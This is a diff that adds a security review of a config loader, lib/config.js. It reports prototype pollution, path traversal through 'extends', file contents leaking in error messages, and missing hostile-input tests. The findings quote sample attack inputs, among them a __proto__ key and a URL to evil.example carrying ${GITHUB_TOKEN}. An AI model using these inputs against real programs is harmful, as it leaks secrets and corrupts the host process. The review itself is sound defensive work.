@@ -1,0 +1,18 @@
+diff --git a/review.txt b/review.txt
+new file mode 100644
+index 0000000..7543d4b
+--- /dev/null
++++ b/review.txt
+@@ -0,0 +1,12 @@
++lib/config.js:94: Prototype pollution. A file with `"extends": "base.json"` and a key `"__proto__": {"polluted": "yes"}` makes merge() write into Object.prototype, so every object in the process then has `polluted === "yes"` (reproduced: `({}).polluted` is "yes" after readConfig).
++lib/config.js:91: Same merge path: any key that is `__proto__` and any nested object reaches Object.prototype, so a stranger's config can change the behavior of unrelated code in the host program (auth checks, option lookups).
++lib/config.js:23: Error message leaks file contents. `extends` pointing at a non-JSON file (e.g. a `.env` with `API_TOKEN=...`) makes JSON.parse fail and the message echoes the start of the file (reproduced: "Unexpected token 'A', "API_TOKEN="..." is not valid JSON"), which reaches the user's terminal or logs.
++lib/config.js:33: `extends` is resolved with no containment, so a stranger's file can read any JSON-parseable file the process can access (`"extends": "../../secret.json"` or an absolute path); combined with the leak at line 23, any readable file's head is exposed.
++lib/config.js:102: Environment variables leak into option values. The default `variables = process.env` (line 13) lets a stranger's file write `"url": "https://evil.example/?t=${GITHUB_TOKEN}"`, so secrets flow into program options that may be printed, logged, or sent over the network.
++lib/config.js:102: Unset variables silently become the literal text "undefined" (reproduced: `"u": "${NOPE_UNSET}"` gives `{ u: 'undefined' }`), so a path or host can become a wrong but valid-looking value with no error.
++lib/config.js:63: Config values skip the option's argParser (and any custom validation, coercion, or InvalidArgumentError) because setOptionValueWithSource stores the raw JSON value; a `--port <n>` option with parseInt or a path/URL validator accepts whatever JSON gives it, which contradicts the comment at lines 68-70 that config must follow the same rules as the command line.
++lib/config.js:71: check() only rejects booleans for required-value options and does no type check otherwise; for a boolean flag (not required) a string such as `"debug": "false"` passes and is stored as a truthy value, so the flag turns on.
++lib/config.js:77: Choices check uses `[].concat(value)`, so a non-variadic option given an array such as `["small"]` passes and stores an array where a scalar is expected; the error message also prints `option.long`, which is undefined for short-only options.
++lib/config.js:21: No size limit or streaming on readFileSync, so a very large stranger-supplied file is read fully into memory before parsing (memory exhaustion); also an `extends` chain of many distinct files has no depth limit.
++lib/config.js:33: A non-string `extends` (number, object, or array) reaches resolve() and throws an unhelpful TypeError instead of a clear config error.
++tests/config.test.js:1: No tests for the hostile-input cases this feature exists for: `__proto__` keys, extends pointing outside the config folder, error text leaking file content, unset `${VAR}`, argParser bypass, and string values for boolean flags. The suite only covers the happy path.
